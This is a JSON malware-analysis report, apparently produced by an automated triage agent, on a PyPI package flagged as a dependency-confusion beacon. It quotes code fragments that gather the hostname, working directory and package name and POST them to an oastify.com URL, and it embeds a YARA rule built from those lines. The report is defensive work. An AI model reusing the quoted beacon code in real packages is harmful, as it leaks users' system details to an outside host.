@@ -1,0 +1,154 @@
+{
+  "package": {
+    "name": "j5gerggnpuiwerbngpiutbgn0iutb0p",
+    "version": "0.0.1",
+    "sha256": "b34e70b72d63c0f0f96a786ea26eef7cf634f084ad3e2e97f65a46b02b20924a",
+    "files_count": 6
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "lokopoil23",
+    "behavior_type": "dependency_confusion_beacon",
+    "confidence": "medium",
+    "sources": [
+      "giống mẫu 2024-10-17-j5gerggnpuiwerbngpiutbgn0iutb0p-v0.0.1",
+      "giống mẫu 2024-10-17-j5gnpuiwerbngpiutbgn0iutb0pfwef-v0.0.1"
+    ]
+  },
+  "behaviors": [
+    {
+      "description": "Gửi thông tin máy ra URL cố định.",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "j5gerggnpuiwerbngpiutbgn0iutb0p/__init__.py",
+        "line": 18,
+        "snippet": "response = requests.post(url, data=data)"
+      },
+      "evidence_ids": [
+        "E1",
+        "E3"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://3gkkr6u2z1a9rinocp0ue4tw1n7ev4jt.oastify.com",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "j5gerggnpuiwerbngpiutbgn0iutb0p/__init__.py",
+        "line": 10
+      }
+    },
+    {
+      "type": "domain",
+      "value": "3gkkr6u2z1a9rinocp0ue4tw1n7ev4jt.oastify.com",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "j5gerggnpuiwerbngpiutbgn0iutb0p/__init__.py",
+        "line": 10
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI j5gerggnpuiwerbngpiutbgn0iutb0p==0.0.1 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1082",
+      "name": "System Information Discovery",
+      "evidence": "semgrep_scan: rule cmp198-host-info-exfil tại j5gerggnpuiwerbngpiutbgn0iutb0p/__init__.py:18",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1041",
+      "name": "Exfiltration Over C2 Channel",
+      "evidence": "semgrep_scan: rule cmp198-host-info-exfil tại j5gerggnpuiwerbngpiutbgn0iutb0p/__init__.py:18",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_lokopoil23\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"b34e70b72d63c0f0f96a786ea26eef7cf634f084ad3e2e97f65a46b02b20924a\"\n        package = \"j5gerggnpuiwerbngpiutbgn0iutb0p==0.0.1\"\n        behavior = \"dependency_confusion_beacon\"\n    strings:\n        $ioc0 = \"3gkkr6u2z1a9rinocp0ue4tw1n7ev4jt.oastify.com\" ascii wide nocase\n        $ioc0_b64 = \"3gkkr6u2z1a9rinocp0ue4tw1n7ev4jt.oastify.com\" base64\n        $near0 = \"response = requests.post(url, data=data)\" ascii\n        $near1 = \"\\\"current_path\\\": CURRENT_PATH\" ascii\n        $near2 = \"\\\"hostname\\\": HOSTNAME,\" ascii\n        $near3 = \"\\\"package_name\\\": PACKAGE_NAME,\" ascii\n        $near4 = \"url = \\\"https://3gkkr6u2z1a9rinocp0ue4tw1n7ev4jt.oastify.com\\\"\" ascii\n        $near5 = \"CURRENT_PATH = os.getcwd()\" ascii\n        $near6 = \"HOSTNAME = os.uname().nodename\" ascii\n        $near7 = \"PACKAGE_NAME = __package__ or os.path.basename(os.path.dirname(o\" ascii\n    condition:\n        filesize < 2MB and (any of ($ioc*) or 6 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 5,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 7350,
+    "seconds": 15.26,
+    "ram_peak_mb": 420.8,
+    "ram_agent_peak_mb": 88.2,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 3,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 1,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-host-info-exfil (dependency_confusion_beacon)",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 11,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 1,
+      "levels": [
+        1
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 1.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 4,
+      "family_filter": "dependency_confusion_beacon",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 530
+    },
+    "package_subdir": "j5gerggnpuiwerbngpiutbgn0iutb0p-0.0.1"
+  },
+  "log_file": "/home/kali/kq-chinhthuc/20261230_231148_inj-khong-guard/logs/20261230_231502_016796_inj08__inj1.jsonl"
+}
